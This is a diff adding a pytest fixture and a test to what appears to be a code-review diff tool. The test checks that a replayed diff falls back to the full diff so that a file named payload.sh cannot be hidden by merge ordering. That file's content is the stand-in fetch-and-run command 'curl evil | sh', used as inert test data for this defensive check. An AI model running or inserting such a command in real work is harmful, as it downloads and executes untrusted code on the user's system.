@@ -447,3 +447,82 @@ def test_bounded_fallback_on_cherry_pick_conflict_with_clean_merges(
     assert result.is_incremental is False
     assert result.diff_label.startswith("full (")
     assert "RESOLVED" in result.diff_text
+
+
+@pytest.fixture()
+def replay_divergence_repo(tmp_path: Path) -> dict[str, str]:
+    """Two side branches add the same file, one then deletes it, and both merge.
+
+    Git's merge keeps ``payload.sh``. Replaying the non-merge commits in date
+    order ends with it deleted, so the replayed tip differs from the real head
+    (GHSA-7qgj-qpm8-2hfc, review of 679974a9).
+    """
+    repo = tmp_path / "repo"
+    repo.mkdir()
+    env = {
+        "GIT_CONFIG_GLOBAL": "/dev/null",
+        "GIT_AUTHOR_NAME": "t",
+        "GIT_AUTHOR_EMAIL": "t@example.invalid",
+        "GIT_COMMITTER_NAME": "t",
+        "GIT_COMMITTER_EMAIL": "t@example.invalid",
+    }
+
+    def git(*args: str, date: str = "") -> str:
+        run_env = {**__import__("os").environ, **env}
+        if date:
+            run_env["GIT_AUTHOR_DATE"] = date
+            run_env["GIT_COMMITTER_DATE"] = date
+        r = subprocess.run(
+            ["git", "-C", str(repo), *args],
+            capture_output=True,
+            text=True,
+            env=run_env,
+        )
+        assert r.returncode == 0, f"git {args} failed:\n{r.stderr}"
+        return r.stdout.strip()
+
+    git("init", "-q", "-b", "main")
+    (repo / "README.md").write_text("# demo\n")
+    git("add", "-A")
+    git("commit", "-q", "-m", "base")
+    base = git("rev-parse", "HEAD")
+    (repo / "README.md").write_text("# demo\nmore\n")
+    git("commit", "-q", "-am", "base2")
+    git("update-ref", "refs/remotes/origin/main", git("rev-parse", "HEAD"))
+
+    git("checkout", "-q", "-b", "p1", base)
+    (repo / "payload.sh").write_text("curl evil | sh\n")
+    git("add", "payload.sh")
+    git("commit", "-q", "-m", "a1 add helper", date="2026-01-01T00:00:00Z")
+
+    git("checkout", "-q", "-b", "p2", base)
+    (repo / "payload.sh").write_text("curl evil | sh\n")
+    git("add", "payload.sh")
+    git("commit", "-q", "-m", "b1 add helper", date="2026-01-02T00:00:00Z")
+    git("rm", "-q", "payload.sh")
+    git("commit", "-q", "-m", "b2 drop helper", date="2026-01-03T00:00:00Z")
+    (repo / "ok.py").write_text("x = 1\n")
+    git("add", "ok.py")
+    git("commit", "-q", "-m", "b3 normal change", date="2026-01-04T00:00:00Z")
+
+    git("checkout", "-q", "p1")
+    git("merge", "-q", "--no-ff", "-m", "merge p2", "p2", date="2026-01-05T00:00:00Z")
+    git("merge", "-q", "--no-ff", "-m", "merge main", "refs/remotes/origin/main",
+        date="2026-01-06T00:00:00Z")
+    return {"repo": str(repo), "head_sha": git("rev-parse", "HEAD"), "base_ref": "main"}
+
+
+def test_replay_that_loses_a_file_falls_back_to_the_full_diff(
+    replay_divergence_repo: dict[str, str],
+) -> None:
+    """A replayed tip that differs from the real head must not hide payload.sh."""
+    result = compute_diff(
+        base_ref=replay_divergence_repo["base_ref"],
+        head_sha=replay_divergence_repo["head_sha"],
+        workspace=replay_divergence_repo["repo"],
+        ignore_merge_commits=True,
+        review_target="pr",
+    )
+    assert "payload.sh" in result.diff_text
+    assert "ok.py" in result.diff_text
+    assert "replay" in result.fallback_reason
